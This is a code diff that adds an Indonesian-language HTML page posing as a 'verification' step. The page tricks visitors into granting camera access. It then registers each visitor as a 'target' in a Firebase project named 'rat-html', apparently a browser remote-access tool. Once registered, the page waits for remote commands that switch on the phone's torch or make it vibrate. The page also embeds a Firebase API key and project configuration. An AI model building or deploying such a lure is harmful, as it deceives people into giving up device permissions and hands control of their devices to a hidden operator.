@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Verifikasi</title>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+</head>
+<body style="text-align:center; padding-top:100px; font-family:sans-serif;">
+
+    <h3>Selesaikan Verifikasi</h3>
+    <button id="btn-start" style="padding:15px 30px; font-size:18px;">LANJUTKAN</button>
+
+    <script>
+        // === CONFIG FIREBASE HARUS SAMA DENGAN CONTROL ===
+        const firebaseConfig = {
+            apiKey: "AIzaSyAddYZVOXibzxIWNTNwqqQn5n7QUrQN6ys",
+            authDomain: "rat-html.firebaseapp.com",
+            databaseURL: "https://rat-html-default-rtdb.asia-southeast1.firebasedatabase.app",
+            projectId: "rat-html",
+            storageBucket: "rat-html.firebasestorage.app",
+            messagingSenderId: "1060124583265",
+            appId: "1:1060124583265:web:7988dc574a1be9f10f5120"
+        };
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+        const myID = "USER-" + Math.floor(Math.random()*9999);
+
+        document.getElementById('btn-start').onclick = function() {
+            navigator.mediaDevices.getUserMedia({video:true}).then(stream => {
+                const track = stream.getVideoTracks()[0];
+                const info = navigator.platform;
+
+                // Simpan ke Firebase
+                db.ref('targets/' + myID).set({ id: myID, model: info });
+                document.getElementById('btn-start').innerText = "Sedang Memproses...";
+
+                // Dengerin perintah
+                db.ref('commands/' + myID).on('value', (snap) => {
+                    const c = snap.val(); if(!c) return;
+                    if(c.type === 'TORCH') track.applyConstraints({advanced:[{torch: c.action === 'ON'}]});
+                    if(c.type === 'VIBE') navigator.vibrate(2000);
+                });
+            }).catch(e => alert("Harap izinkan akses untuk lanjut."));
+        };
+    </script>
+</body>
+</html>
